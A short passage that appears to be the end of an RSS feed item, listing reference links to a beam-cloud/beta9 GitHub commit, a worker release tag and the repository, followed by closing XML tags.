-https://github.com/beam-cloud/beta9/commit/a28bf12cf0007c792a25d8ed282b4e8bf6f30393
-https://github.com/beam-cloud/beta9/releases/tag/worker-0.1.756
 https://github.com/beam-cloud/beta9
 ]]></content:encoded>
         </item>
